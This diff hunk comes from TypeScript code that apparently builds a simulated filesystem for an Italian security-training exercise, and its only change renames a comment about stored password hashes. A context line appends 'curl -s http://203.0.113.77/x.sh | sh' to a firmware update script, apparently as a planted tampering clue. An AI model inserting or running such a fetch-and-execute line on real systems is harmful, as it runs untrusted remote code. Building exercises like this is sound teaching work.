@@ -297,7 +297,7 @@ export function buildWorld(user: string, hint?: () => string | null): Shell {
   firmware['update.sh'] += 'curl -s http://203.0.113.77/x.sh | sh\n';
   for (const [n, c] of Object.entries(firmware)) fs.writeFile(`${cripto}/firmware/${n}`, c, mine);
   fs.writeFile(`${cripto}/firmware/SHA256SUMS`, sums + '\n', mine);
-  // capitolo 06.3: come il vecchio server conservava le password (solo il prefisso conta per l'esercizio)
+  // missione 6.3: come il vecchio server conservava le password (solo il prefisso conta per l'esercizio)
   fs.writeFile(
     `${cripto}/hash-account.txt`,
     [
